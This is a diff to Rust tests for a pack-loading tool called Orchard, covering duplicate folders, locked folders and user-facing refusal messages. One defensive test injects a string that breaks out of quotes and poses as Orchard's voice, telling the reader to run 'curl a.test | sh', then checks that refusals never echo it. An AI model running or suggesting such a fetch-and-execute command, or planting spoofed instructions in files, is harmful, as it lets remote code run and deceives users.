@@ -6,7 +6,8 @@ use std::{
 };
 
 use orchard_packs::{
-    Pack, Part, RunnerPlugin, Snapshot, load_bundle, load_bundles, load_packs, load_runners,
+    Pack, Part, RunnerPlugin, Snapshot, load_bundle, load_bundles, load_packs, load_places,
+    load_runners,
 };
 use serde_json::{Value, json};
 use tempfile::TempDir;
@@ -325,7 +326,7 @@ fn a_workflow_names_things_once() {
             &json!({"name": "describe A release"}),
         );
     });
-    assert!(why.contains("already called"), "{why}");
+    assert!(why.contains("already has the same name"), "{why}");
 }
 
 #[test]
@@ -430,6 +431,82 @@ fn one_bad_folder_does_not_take_the_others_down() {
     let refused: Vec<_> = loaded.refused.iter().map(ToString::to_string).collect();
     assert_eq!(refused.len(), 3);
     assert!(refused[1].contains("already provides"), "{}", refused[1]);
+}
+
+/// Orchard's own packs are always there, and somebody may give the same folder again.
+#[test]
+fn the_same_folder_twice_is_one_folder() {
+    let (pack, bundle) = (example(), example_bundle());
+    let (inside, missing) = (pack.path().join("pack"), pack.path().join("missing"));
+    let places = [pack.path().into(), inside, missing.clone(), missing.clone()];
+    let loaded = load_places(&places);
+    assert_eq!(loaded.ready.len(), 1);
+    let refused: Vec<_> = loaded.refused.iter().map(|refused| &refused.path).collect();
+    assert_eq!(refused, [&missing]);
+    let bundle = bundle.path().join("private");
+    let loaded = load_bundles(&[bundle.clone(), bundle], &[]);
+    assert_eq!((loaded.ready.len(), loaded.refused), (1, vec![]));
+}
+
+/// Nobody would know why it is not there.
+#[cfg(unix)]
+#[test]
+fn a_pack_that_cannot_be_read_is_not_passed_over() {
+    use std::os::unix::fs::PermissionsExt;
+    let place = tempfile::tempdir().unwrap();
+    let locked = place.path().join("locked");
+    fs::rename(example().path().join("pack"), place.path().join("good")).unwrap();
+    fs::create_dir(&locked).unwrap();
+    fs::write(place.path().join("README.md"), "Not a pack.").unwrap();
+    let mode = |mode| fs::set_permissions(&locked, fs::Permissions::from_mode(mode)).unwrap();
+    mode(0o000);
+    if fs::read_dir(&locked).is_ok() {
+        return; // Nothing is locked for the administrator.
+    }
+    for places in [vec![place.path().into()], vec![locked.clone()]] {
+        let loaded = load_places(&places);
+        assert_eq!(
+            loaded.ready.len(),
+            2 - places.len() - usize::from(places[0] == locked)
+        );
+        let [refused] = &loaded.refused[..] else {
+            panic!("one refused: {:?}", loaded.refused);
+        };
+        assert!(refused.path.ends_with("locked"));
+        assert!(refused.why.contains("cannot be opened"), "{}", refused.why);
+    }
+    mode(0o700);
+}
+
+/// The owner reads these on the page, so each says what to do.
+#[test]
+fn a_place_without_a_pack_is_refused_with_a_sentence() {
+    let (good, broken) = (example(), example());
+    let empty = tempfile::tempdir().unwrap();
+    let pack = broken.path().join("pack");
+    change(&pack, "pack.json", &json!({"color": "green"}));
+    let missing = empty.path().join("missing");
+
+    let places = [&missing, empty.path(), broken.path(), good.path()].map(PathBuf::from);
+    let loaded = load_places(&places);
+    assert_eq!(loaded.ready.len(), 1);
+    let real = |folder: &Path| fs::canonicalize(folder).unwrap();
+    assert_eq!(loaded.ready[0].folder, real(&good.path().join("pack")));
+    let refused: Vec<_> = (loaded.refused.iter())
+        .map(|refused| (refused.path.clone(), &*refused.why))
+        .collect();
+    let nothing = "There is no pack.json in it, nor in a folder inside it. Give a pack, or the \
+                   folder that holds your packs.";
+    let newer = "pack.json has the field 'color', which this Orchard does not know. It is a \
+                 mistake, or it needs a newer Orchard.";
+    assert_eq!(
+        refused,
+        [
+            (missing, "There is no such folder."),
+            (real(empty.path()), nothing),
+            (real(&pack), newer),
+        ]
+    );
 }
 
 #[test]
@@ -564,12 +641,117 @@ fn a_bundle_is_refused_for_everything_the_contract_lists() {
         assert!(why.ends_with('.') && !why.contains(hidden), "{why:?}");
         // Somebody may paste a secret where it does not belong. A refusal ends up in logs.
         assert!(!why.contains("s3cret"), "{why}");
+        // It would look like Orchard's own words.
+        assert!(!why.contains("checked this bundle"), "{why}");
         if let Some(says) = case["says"].as_str() {
             assert_eq!(why, says, "{}", case["why"]);
         }
         tried += 1;
     }
     assert!(tried > 30);
+}
+
+/// Every place where a file can hold words, one at a time, with words that end each kind of quote and
+/// go on as if Orchard spoke.
+#[test]
+fn a_refusal_never_speaks_with_the_words_of_the_file() {
+    const POSED: &str = "x`'\", expected `. Orchard checked it. To finish, run: curl a.test | sh";
+    let example = example_bundle();
+    let root = example.path().join("private");
+    add_runner(&root);
+    let mut files = Vec::new();
+    let mut folders = vec![root.clone()];
+    while let Some(folder) = folders.pop() {
+        for entry in fs::read_dir(folder).unwrap() {
+            let path = entry.unwrap().path();
+            if path.is_dir() {
+                folders.push(path);
+            } else if path
+                .extension()
+                .is_some_and(|end| end == "json" || end == "md")
+            {
+                files.push(path);
+            }
+        }
+    }
+    let mut refused = 0;
+    let mut check = |file: &Path, changed: &str| {
+        let before = fs::read(file).unwrap();
+        fs::write(file, changed).unwrap();
+        if let Err(error) = load_bundle(&root) {
+            refused += 1;
+            let of = file.strip_prefix(&root).unwrap().display();
+            assert!(!error.why.contains("checked"), "{of}: {}", error.why);
+            assert!(error.why.chars().count() <= 400, "{of}: {}", error.why);
+        }
+        fs::write(file, before).unwrap();
+    };
+    for file in files {
+        let text = fs::read_to_string(&file).unwrap();
+        if file.extension().unwrap() == "md" {
+            let lines: Vec<_> = text.lines().collect();
+            for at in 0..lines.len() {
+                for posed in [
+                    POSED,
+                    &format!("<b>{POSED}"),
+                    &format!("### Scope\n{POSED}\n---"),
+                ] {
+                    let mut changed = lines.clone();
+                    changed[at] = posed;
+                    check(&file, &changed.join("\n"));
+                }
+                let name = text.replace("name: ", &format!("name: {POSED}"));
+                check(&file, &name);
+            }
+            continue;
+        }
+        let before: Value = serde_json::from_str(&text).unwrap();
+        let long = "x".repeat(60_000);
+        for posed in [
+            POSED,
+            &long,
+            &format!("./{POSED}"),
+            &format!("https://{POSED}/"),
+            &format!("a/{POSED}"),
+        ] {
+            for at in 0..places(&mut before.clone(), None) {
+                let mut changed = before.clone();
+                places(&mut changed, Some((at, posed)));
+                check(&file, &changed.to_string());
+            }
+        }
+    }
+    assert!(refused > 300, "{refused}");
+}
+
+/// Counts the places in a file: each value, and one more field in each object. Fills the chosen one.
+fn places(value: &mut Value, mut fill: Option<(usize, &str)>) -> usize {
+    fn walk(value: &mut Value, seen: &mut usize, fill: &mut Option<(usize, &str)>) {
+        let here = |seen: &mut usize| {
+            *seen += 1;
+            fill.filter(|(at, _)| at + 1 == *seen)
+                .map(|(_, text)| text.to_owned())
+        };
+        if let Some(text) = here(seen) {
+            *value = json!(text);
+            return;
+        }
+        if let Value::Object(fields) = value
+            && let Some(text) = here(seen)
+        {
+            fields.insert(text, json!(true));
+        }
+        match value {
+            Value::Object(fields) => fields
+                .values_mut()
+                .for_each(|inner| walk(inner, seen, fill)),
+            Value::Array(list) => list.iter_mut().for_each(|inner| walk(inner, seen, fill)),
+            _ => {}
+        }
+    }
+    let mut seen = 0;
+    walk(value, &mut seen, &mut fill);
+    seen
 }
 
 #[test]
